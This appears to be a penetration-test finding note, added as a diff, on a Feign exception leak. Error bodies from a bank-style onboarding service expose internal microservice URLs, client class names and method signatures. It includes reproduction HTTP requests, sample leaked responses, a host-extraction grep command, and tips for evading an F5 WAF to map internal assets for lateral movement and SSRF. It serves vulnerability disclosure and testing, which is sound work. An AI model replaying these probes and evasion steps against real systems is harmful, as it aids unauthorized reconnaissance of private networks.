@@ -1,0 +1,94 @@
+# Spring Cloud Feign 未捕获异常 → 500 错误体泄露内部微服务基址与客户端方法签名
+
+## 原理
+BFF 用 Feign 调下游。下游返回非 2xx（本例 422 Unprocessable Entity）时，
+Feign 抛出 FeignException，其 message 形如：
+
+  [422 ] during [GET] to [https://<internal-ad-host>/<env>/<svc>/api/v2/xxx?canal=ONBU&concepto=ACEPTADOS]
+  [ApiTycClient#obtenerTycVigente(String,String)]: [{"estado":"UnprocessableEntity",...}]
+
+BFF 的全局异常处理器把 e.getMessage() 原样放进业务错误体的 detalle，
+于是匿名调用方一次性拿到：下游完整 URL（内网 AD 域名 + 环境 + 服务路径 + 查询参数）、
+Feign 接口类名、方法名、形参类型、下游错误 DTO 的 origen 服务标识与 spvtrack_id。
+
+## 已确认触发面（同根因，多条独立路由）
+| 路由 | 形态 | 回显 |
+|---|---|---|
+| GET /onboarding/api/v1.0/terminos-y-condiciones/aceptados | 无参数、零会话 | 500 / 1283B（finding#1226，本次新增） |
+| GET /onboarding/api/v1.0/terminos-y-condiciones/aceptacion | 无参数 | 500 / 1283B（finding#268） |
+| GET /onboarding/api/v1.0/terminos-y-condiciones/RENAPER | 非法 concepto 枚举 | 500 / 1271B（finding#1167） |
+| GET /onboarding/api/v1.0/personalizacion/sucursal | 换模块 | 泄露 com.<org>.bff.onboardingunico 包名 |
+
+不属于透传面（判定为对照/负控）：
+- GET /onboarding/api/v1.0/terminos-y-condiciones/aceptados/{id} → 404 / 143B 结构化 JSON
+- GET /onboarding/api/v1.0/terminos-y-condiciones         → 404 / 124B 结构化 JSON
+- GET /onboarding/api/v1.0/parametria                     → 200 / 381B 正常参数表，无内部串
+
+## 复现
+
+### 1) 最小触发 A（finding#1226，无参数、零会话，最省事）
+GET /onboarding/api/v1.0/terminos-y-condiciones/aceptados HTTP/1.1
+Host: <TARGET_HOST>
+User-Agent: Mozilla/5.0 ... Chrome/131
+
+响应：HTTP/1.1 500，Content-Type: application/problem+json;charset=UTF-8，1283B
+
+{
+  "estado":"Internal Server Error","codigo":500,"tipo":"TECNICO",
+  "detalle":"[422 ] during [GET] to [https://<internal-ad-host>/<org>/prod/ventas-y-servicios/
+   gestion-clientes/terminos-y-condiciones/api/v2/terminosycondiciones-vigente?canal=ONBU
+   &concepto=ACEPTADOS] [ApiTycClient#obtenerTycVigente(String,String)]:
+   [{\"estado\":\"UnprocessableEntity\",\"codigo\":422,\"tipo\":\"negocio\",
+   \"detalle\":\"El concepto: ACEPTADOS es invalido.\",
+   \"errores\":[{\"codigo\":422,\"titulo\":\"...\",\"origen\":\"Spv.TermsAndConditions.Service\",
+   \"detalle\":\"\",\"spvtrack_id\":\"0HNPB4S2JLQNN:00000055\"}]}]",
+  "errores":[{"codigo":"10001","titulo":"Error genérico","origen":"UnprocessableEntity", ...}]
+}
+
+重放（间隔 3.5s）→ 仍 500 / 1283B，spvtrack_id 变为 0HNQ1EHVJNSK6:0000005A（递增，证明真打下游）。
+
+### 2) 最小触发 B（非法 concepto 枚举值，1271B）
+GET /onboarding/api/v1.0/terminos-y-condiciones/RENAPER
+→ 500 / 1271B，detalle 内 concepto=RENAPER，其余字段同上。
+其它等价非法值：TTYCC%20RENAPER、TTYCC_RENAPER'
+
+### 3) 对照（必做：证明是选择性透传而非统一拦截）
+GET /onboarding/api/v1.0/terminos-y-condiciones/TTYCC_RENAPER
+→ 200 / 9329B，{"id":"...","texto":"<p>TÉRMINOS Y CONDICIONES..."}
+即：合法 concepto 正常返回条款全文 → 该端点同时是 concept 合法性 oracle。
+
+GET /onboarding/api/v1.0/parametria → 200 / 381B，业务参数表，无内部 URL/类名。
+
+### 4) 换路由 / 换模块（拿包名与实体类名）
+GET /onboarding/api/v1.0/terminos-y-condiciones/990000001 → 同 500，同内部 URL
+GET /onboarding/api/v1.0/personalizacion/sucursal → 泄露 com.<org>.bff.onboardingunico 包名
+
+## 判据
+1. HTTP 500，body 含 "tipo":"TECNICO" 与 "detalle"；
+2. detalle 内出现 Feign 特征串：
+   `[<status> ] during [<METHOD>] to [<URL>] [<ClientClass>#<method>(<sig>)]`
+   以及 errores[].origen 中的下游服务标识/内部 DTO 包名；
+3. 同域存在合法端点 200 对照，排除 WAF 统一拦截页。
+三条齐即成立。抽内网资产：
+grep -oE 'https?://[^]"]+' resp.json | sort -u
+
+## 失败原因
+- 本机代理污染：拿不到真实 500，或拿到代理页 → 必须 --noproxy '*'。
+- 边缘 WAF：F5 ASM 按「URL×方法」拦截，命中时返回固定长度（本例 9819B）HTML
+  「Solicitud Rechazada」而非 JSON 500 → 换方法/换同模块其它路由/换 concept 形态。
+- 调用形态过于"合法"：被上游参数校验拦成 400/404，没打到下游 → 用缺 ID /
+  非法枚举值形态触发下游调用。
+- 上游已加统一错误包装：detalle 变成通用文案 → 该点失效，改扫同域其它 /api/ 模块。
+
+## 影响
+- 内网拓扑测绘：拿到内部 AD 域名、环境名（prod/uat）、微服务路径规范。
+- 微服务契约还原：类名 + 方法名 + 形参类型 = 接口语义与参数个数。
+- spvtrack_id 递增说明下游链路真实执行（佐证非伪造响应）。
+- 为内网横向与 SSRF 提供确切目标地址；本身不直接泄露客户数据，单点可利用性低。
+
+## 相邻条目
+- OBI /obi/prestamos 缺 X-Usuario → 500 回显 cache-canales URL（同构，不同入口）。
+- 本环境内部域名 api.gscorp.ad 公网不可达（zone 停放，返回 JS challenge），
+  不要拿公网去打泄露出来的内部域名。
+- 同域其它 /terminos-y-condiciones 非透传面记录：/aceptados/{id} 404、路径本身 404、
+  /parametria 200 —— 可作为界定透传边界的负控基线。
